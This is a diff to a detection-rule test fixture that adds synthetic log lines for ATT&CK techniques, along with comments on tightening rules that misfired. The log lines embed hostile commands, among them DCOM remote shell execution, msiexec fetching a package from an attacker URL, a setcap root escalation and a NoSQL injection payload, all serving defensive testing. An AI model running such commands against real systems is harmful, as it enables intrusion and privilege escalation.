@@ -494,6 +494,20 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1610", desc: "Unauthenticated kubelet API exec on port 10250", line: '<14>Jul  2 12:06:00 k8s-node01 kubelet: 203.0.113.7 - - "POST /run/prod/web-7f9/web HTTP/1.1" 200 anonymous kubelet api unauthenticated request to 10250' },
   { technique: "T1190", desc: "NoSQL injection via $where javascript operator", line: '<14>Jul  2 12:07:00 web01 nginx: 203.0.113.7 - - [02/Jul/2026:12:07:00 +0000] "POST /api/login HTTP/1.1" 200 331 body="{\"user\":{\"$where\":\"function(){return true}\"}} nosql inject"' },
 
+  // ── Thirteenth pass: the vocabulary audit's own worklist ──────────────────
+  // Rather than probing techniques and finding these one at a time, this pass
+  // took the list the vocabulary audit produces — rules where EVERY way to fire
+  // runs through a word that names the analyst's conclusion — and wrote a real
+  // vendor line for each. Sixteen leads down to ten; the ten that remain are
+  // vertical-specific (ATM, medical devices, trading, historians) or genuinely
+  // need state a pattern cannot hold, and the source now says which is which.
+  { technique: "T1484.001", desc: "GPO object modified in the directory (5136)", line: '<13>Aug  3 12:00:00 DC01 Microsoft-Windows-Security-Auditing: 5136 A directory service object was modified. Object Class: groupPolicyContainer Object DN: CN={31B2F340-016D-11D2-945F-00C04FB984F9},CN=Policies,CN=System,DC=corp,DC=local Attribute LDAP Display Name: gPCMachineExtensionNames Subject Account Name: attacker' },
+  { technique: "T1021.003", desc: "DCOM lateral movement via MMC20.Application", line: '<13>Aug  3 12:00:00 WIN01 Microsoft-Windows-PowerShell: EventID=4104 Creating Scriptblock text: [activator]::CreateInstance([type]::GetTypeFromProgID("MMC20.Application","10.0.0.9")).Document.ActiveView.ExecuteShellCommand("cmd.exe",$null,"/c powershell -w hidden","7")' },
+  { technique: "T1574.001", desc: "DLL search-order hijack — version.dll loaded from AppData", line: '<13>Aug  3 12:00:00 WIN01 Sysmon: Image loaded: ImageLoaded: C:\\\\Users\\\\bob\\\\AppData\\\\Local\\\\Temp\\\\vendorapp\\\\version.dll Signed: false SignatureStatus: Unavailable Image: C:\\\\Users\\\\bob\\\\AppData\\\\Local\\\\Temp\\\\vendorapp\\\\app.exe' },
+  { technique: "T1548.001", desc: "Linux capability granting root on an interpreter", line: '<86>Aug  3 12:00:00 lnx01 bash: setcap cap_setuid+ep /usr/bin/python3.11  by uid=0' },
+  { technique: "T1218.007", desc: "msiexec pulling a package from an attacker URL", line: '<13>Aug  3 12:00:00 WIN01 Sysmon: Process Create: Image: C:\\\\Windows\\\\System32\\\\msiexec.exe CommandLine: msiexec.exe /i https://203.0.113.9/a.msi /qn ParentImage: C:\\\\Windows\\\\System32\\\\cmd.exe' },
+  { technique: "T1583.006", desc: "Instance launched in a region the company never uses", line: '{"eventVersion":"1.08","eventSource":"ec2.amazonaws.com","eventName":"RunInstances","awsRegion":"ap-east-1","sourceIPAddress":"203.0.113.9","userIdentity":{"userName":"attacker"},"requestParameters":{"instanceType":"g5.12xlarge","maxCount":8}}' },
+
   // ── Proof for two rules whose gates were tightened ─────────────────────────
   // Both rules previously matched ordinary traffic (see CHANGELOG): the STS one
   // matched every EC2/Lambda instance-profile AssumeRole, and the PAM one matched
@@ -510,4 +524,16 @@ export const SCENARIOS: Scenario[] = [
   // irreversible variant: it destroys soft-deleted material past recovery.
   { technique: "T1485", desc: "Azure Key Vault key deleted from a production vault", line: '{"time":"2026-07-02T12:30:00Z","resourceId":"/SUBSCRIPTIONS/1111/RESOURCEGROUPS/PROD-RG/PROVIDERS/MICROSOFT.KEYVAULT/VAULTS/PROD-KV","operationName":"KeyDelete","category":"AuditEvent","resultType":"Success","callerIpAddress":"203.0.113.7","identity":{"claim":{"unique_name":"attacker@corp.com"}},"properties":{"id":"https://prod-kv.vault.azure.net/keys/tde-master/9f8e7d"}}' },
   { technique: "T1485", desc: "Azure Key Vault secret purged past recovery", line: '{"time":"2026-07-02T12:31:00Z","resourceId":"/SUBSCRIPTIONS/1111/RESOURCEGROUPS/PROD-RG/PROVIDERS/MICROSOFT.KEYVAULT/VAULTS/PROD-KV","operationName":"SecretPurge","category":"AuditEvent","resultType":"Success","callerIpAddress":"203.0.113.7","identity":{"claim":{"unique_name":"attacker@corp.com"}},"properties":{"id":"https://prod-kv.vault.azure.net/secrets/db-password/abc123"}}' },
+
+  // ── AWS snapshot exposure, and the root key AWS says never to create ───────
+  // "AWS RDS Snapshot Made Public" required only the event name and the word
+  // "restore", so it fired on the REVOKE too (now a clean-corpus line) and on a
+  // one-account share. Requiring the public grant is what makes the two lines
+  // below the rule's proof rather than its whole event class.
+  { technique: "T1537", desc: "RDS snapshot restore attribute granted to all — publicly exposed", line: '{"eventVersion":"1.08","userIdentity":{"type":"IAMUser","userName":"attacker"},"eventSource":"rds.amazonaws.com","eventName":"ModifyDBSnapshotAttribute","sourceIPAddress":"203.0.113.7","requestParameters":{"dBSnapshotIdentifier":"prod-db-snap","attributeName":"restore","valuesToAdd":["all"]},"eventType":"AwsApiCall"}' },
+  { technique: "T1537", desc: "Aurora cluster snapshot shared to an unrecognized AWS account", line: '{"eventVersion":"1.08","userIdentity":{"type":"IAMUser","userName":"attacker"},"eventSource":"rds.amazonaws.com","eventName":"ModifyDBClusterSnapshotAttribute","sourceIPAddress":"203.0.113.7","requestParameters":{"dBClusterSnapshotIdentifier":"prod-cluster-snap","attributeName":"restore","valuesToAdd":["999988887777"]},"eventType":"AwsApiCall"}' },
+  // The critical rule for this event matched only PROSE ("root account AccessKey
+  // create"); the CloudTrail record renders as `CreateAccessKey by
+  // arn:aws:iam::<id>:root` and fired none of its alternatives.
+  { technique: "T1098", desc: "AWS root account programmatic access key created", line: '{"eventVersion":"1.08","userIdentity":{"type":"Root","arn":"arn:aws:iam::111122223333:root","accountId":"111122223333"},"eventSource":"iam.amazonaws.com","eventName":"CreateAccessKey","sourceIPAddress":"203.0.113.7","responseElements":{"accessKey":{"accessKeyId":"AKIAEXAMPLE","status":"Active","userName":"root"}},"eventType":"AwsApiCall"}' },
 ];
